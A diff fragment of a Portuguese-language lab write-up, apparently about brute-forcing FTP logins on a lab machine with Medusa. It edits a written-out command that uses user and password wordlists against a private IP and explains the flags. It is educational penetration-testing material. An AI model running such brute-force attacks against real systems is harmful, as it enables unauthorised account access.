@@ -42,10 +42,10 @@ echo -e "123456\npassword\nqwerty\nmsfadmin" > users.txt
 O protocolo FTP transmite dados em texto claro e, quando mal configurado, permite múltiplas tentativas consecutivas de autenticação sem bloqueio.
 
 Comando utilizado:
-medusa -h 192.168.10.18 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4
+medusa -h 192.168.10.18 -U users.txt -P pass.txt -M ftp -t 4
 -h: IP do host alvo.
 
--U / -P: Caminhos para as wordlists de usuários e senhas.
+-U -P: Caminhos para as wordlists de usuários e senhas.
 
 -M ftp: Módulo correspondente ao serviço alvo.
 
